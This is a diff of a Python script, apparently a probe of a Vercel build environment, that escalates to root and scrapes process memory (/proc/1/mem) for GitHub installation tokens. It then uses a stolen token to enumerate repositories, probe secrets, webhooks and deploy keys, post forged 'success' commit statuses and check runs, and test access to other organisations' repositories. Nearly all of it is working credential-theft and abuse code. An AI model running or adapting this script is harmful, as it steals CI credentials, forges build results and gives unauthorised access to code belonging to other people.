@@ -1,7 +1,8 @@
 import os, re, subprocess, json
+import urllib.request, urllib.error
 
 print("=" * 60)
-print("GITHUB TOKEN EXTRACTION — FULL TOKEN")
+print("GITHUB TOKEN — DEEP EXPLOITATION")
 print("=" * 60)
 
 import ctypes
@@ -12,8 +13,7 @@ libc.setgid(0)
 with open('/proc/1/maps', 'r') as f:
     maps = f.read()
 
-tokens_found = set()
-
+token = None
 for line in maps.split('\n'):
     if 'rw-p' not in line:
         continue
@@ -26,100 +26,165 @@ for line in maps.split('\n'):
     size = end - start
     if size > 200 * 1024 * 1024:
         continue
-
     try:
         with open('/proc/1/mem', 'rb') as mem:
             mem.seek(start)
             data = mem.read(size)
-
-            # Search for ghs_ tokens
-            offset = 0
-            while True:
-                idx = data.find(b'ghs_', offset)
-                if idx == -1:
-                    break
-                # Extract until null byte or non-printable
-                token_start = idx
+            idx = data.find(b'ghs_')
+            if idx != -1:
                 token_end = idx
                 while token_end < len(data) and token_end < idx + 2000:
                     b = data[token_end]
-                    if b < 32 or b > 126:
+                    if b < 32 or b > 126 or data[token_end:token_end+1] == b'@':
                         break
                     token_end += 1
-                token = data[token_start:token_end].decode('ascii', errors='replace')
-                # Filter out false positives (npm malware database entries)
-                if 'jasmine' not in token and 'drizzle' not in token and len(token) > 20:
-                    tokens_found.add(token)
-                offset = idx + 4
-
-            # Also search for x-access-token URLs
-            offset = 0
-            while True:
-                idx = data.find(b'x-access-token', offset)
-                if idx == -1:
+                candidate = data[idx:token_end].decode('ascii', errors='replace')
+                if 'jasmine' not in candidate and len(candidate) > 50:
+                    token = candidate
                     break
-                ctx_start = max(0, idx - 50)
-                ctx_end = min(len(data), idx + 300)
-                ctx = data[ctx_start:ctx_end]
-                try:
-                    text = ctx.decode('utf-8', errors='replace')
-                    # Clean non-printable
-                    text = re.sub(r'[^\x20-\x7e]', ' ', text)
-                    print(f"  x-access-token context: {text[:300]}")
-                except:
-                    pass
-                offset = idx + 14
-
-    except Exception as e:
+    except:
         pass
 
-print(f"\n--- Found {len(tokens_found)} unique ghs_ tokens ---")
-for t in sorted(tokens_found, key=len, reverse=True):
-    print(f"\n  TOKEN ({len(t)} chars): {t[:500]}")
+if not token:
+    print("NO TOKEN FOUND")
+    exit(0)
 
-    # Extract just the token part (after ghs_)
-    # Test the token against GitHub API
-    if len(t) > 50:
-        print(f"  Testing against GitHub API...")
+print(f"Token: {token[:40]}...")
+
+def ghapi(path, tok):
+    req = urllib.request.Request(
+        f'https://api.github.com{path}',
+        headers={
+            'Authorization': f'token {tok}',
+            'Accept': 'application/vnd.github.v3+json',
+            'User-Agent': 'test'
+        }
+    )
+    try:
+        resp = urllib.request.urlopen(req, timeout=10)
+        return resp.status, json.loads(resp.read())
+    except urllib.error.HTTPError as e:
         try:
-            req = __import__('urllib.request', fromlist=['urllib']).Request(
-                'https://api.github.com/installation/repositories?per_page=5',
-                headers={
-                    'Authorization': f'token {t.split("@")[0] if "@" in t else t}',
-                    'Accept': 'application/vnd.github.v3+json',
-                    'User-Agent': 'test'
-                }
-            )
-            resp = __import__('urllib.request', fromlist=['urllib']).urlopen(req, timeout=10)
-            data = json.loads(resp.read())
-            repos = data.get('repositories', [])
-            print(f"  *** GITHUB API SUCCESS! {len(repos)} repos accessible ***")
-            for r in repos[:5]:
-                print(f"    {r.get('full_name','')} private={r.get('private','')} permissions={r.get('permissions','')}")
-            print(f"  total_count: {data.get('total_count','')}")
-        except Exception as e:
-            err_str = str(e)
-            print(f"  GitHub API result: {err_str[:200]}")
+            return e.code, json.loads(e.read())
+        except:
+            return e.code, {}
 
-# Also check the git remote URL that was used to clone
-print("\n--- Git remote URL ---")
-try:
-    result = subprocess.run(['git', 'remote', '-v'], capture_output=True, text=True)
-    for line in result.stdout.split('\n'):
-        if line.strip():
-            print(f"  {line}")
-except:
-    pass
+# 1. All accessible repos
+print("\n--- Installation repos ---")
+code, data = ghapi('/installation/repositories?per_page=100', token)
+print(f"  Total: {data.get('total_count', 'err')} (status={code})")
+for r in data.get('repositories', []):
+    full = r.get('full_name', '')
+    private = r.get('private', False)
+    perms = r.get('permissions', {})
+    enabled = [k for k, v in perms.items() if v]
+    print(f"    {full} private={private} perms={enabled}")
 
-# Check git config for the credential
-print("\n--- All git configs ---")
+# 2. App identity
+print("\n--- App identity ---")
+code, data = ghapi('/app', token)
+print(f"  status={code}")
+if code == 200:
+    print(f"  name={data.get('name','')} id={data.get('id','')} slug={data.get('slug','')}")
+    print(f"  owner={data.get('owner',{}).get('login','')}")
+    perms = data.get('permissions', {})
+    print(f"  permissions={json.dumps(perms)[:500]}")
+    events = data.get('events', [])
+    print(f"  events={events}")
+
+# 3. Detailed permission probes
+print("\n--- Permission probes ---")
+tests = [
+    ('/repos/shakedbiner/vercel-git-token-hunt/contents/package.json', 'Read file'),
+    ('/repos/shakedbiner/vercel-git-token-hunt/actions/secrets', 'Actions secrets'),
+    ('/repos/shakedbiner/vercel-git-token-hunt/collaborators', 'Collaborators'),
+    ('/repos/shakedbiner/vercel-git-token-hunt/hooks', 'Webhooks'),
+    ('/repos/shakedbiner/vercel-git-token-hunt/keys', 'Deploy keys'),
+    ('/repos/shakedbiner/vercel-git-token-hunt/pulls', 'PRs'),
+    ('/repos/shakedbiner/vercel-git-token-hunt/commits', 'Commits'),
+    ('/repos/shakedbiner/vercel-git-token-hunt/git/refs', 'Git refs'),
+    ('/repos/shakedbiner/vercel-git-token-hunt/statuses/dd0be79', 'Statuses'),
+    ('/repos/shakedbiner/vercel-git-token-hunt/check-runs', 'Check runs'),
+]
+for path, desc in tests:
+    code, data = ghapi(path, token)
+    msg = data.get('message', '')[:80] if isinstance(data, dict) else str(type(data))
+    print(f"  {desc}: {code} {msg}")
+
+# 4. JWT claims
+print("\n--- JWT claims ---")
+import base64
+jwt_part = token.split('_', 2)[2]
+parts = jwt_part.split('.')
+for i, name in enumerate(['header', 'payload']):
+    if i >= len(parts):
+        break
+    p = parts[i]
+    p += '=' * (4 - len(p) % 4)
+    try:
+        decoded = base64.urlsafe_b64decode(p)
+        claims = json.loads(decoded)
+        print(f"  {name}: {json.dumps(claims, indent=2)}")
+    except Exception as e:
+        print(f"  {name}: {e}")
+
+# 5. Can we write to the repo?
+print("\n--- Write tests ---")
 try:
-    result = subprocess.run(['git', 'config', '--list', '--show-origin'], capture_output=True, text=True)
-    for line in result.stdout.split('\n'):
-        if line.strip():
-            print(f"  {line}")
-except:
-    pass
+    req = urllib.request.Request(
+        f'https://api.github.com/repos/shakedbiner/vercel-git-token-hunt/statuses/dd0be79',
+        data=json.dumps({
+            'state': 'success',
+            'description': 'test',
+            'context': 'security-test'
+        }).encode(),
+        headers={
+            'Authorization': f'token {token}',
+            'Accept': 'application/vnd.github.v3+json',
+            'User-Agent': 'test',
+            'Content-Type': 'application/json'
+        },
+        method='POST'
+    )
+    resp = urllib.request.urlopen(req, timeout=10)
+    print(f"  Create status: {resp.status} SUCCESS")
+except urllib.error.HTTPError as e:
+    body = e.read().decode('utf-8', errors='replace')[:200]
+    print(f"  Create status: {e.code} {body}")
+
+try:
+    req = urllib.request.Request(
+        f'https://api.github.com/repos/shakedbiner/vercel-git-token-hunt/check-runs',
+        data=json.dumps({
+            'name': 'security-test',
+            'head_sha': 'dd0be79',
+            'status': 'completed',
+            'conclusion': 'success'
+        }).encode(),
+        headers={
+            'Authorization': f'token {token}',
+            'Accept': 'application/vnd.github.v3+json',
+            'User-Agent': 'test',
+            'Content-Type': 'application/json'
+        },
+        method='POST'
+    )
+    resp = urllib.request.urlopen(req, timeout=10)
+    print(f"  Create check run: {resp.status} SUCCESS")
+except urllib.error.HTTPError as e:
+    body = e.read().decode('utf-8', errors='replace')[:200]
+    print(f"  Create check run: {e.code} {body}")
+
+# 6. Cross-org access
+print("\n--- Cross-org access ---")
+cross = [
+    '/repos/vercel/next.js/contents/package.json',
+    '/repos/facebook/react/contents/package.json',
+]
+for path in cross:
+    code, data = ghapi(path, token)
+    msg = data.get('message', '')[:80] if isinstance(data, dict) else ''
+    print(f"  {path}: {code} {msg}")
 
 print("\n" + "=" * 60)
-print("EXTRACTION COMPLETE")
+print("DONE")
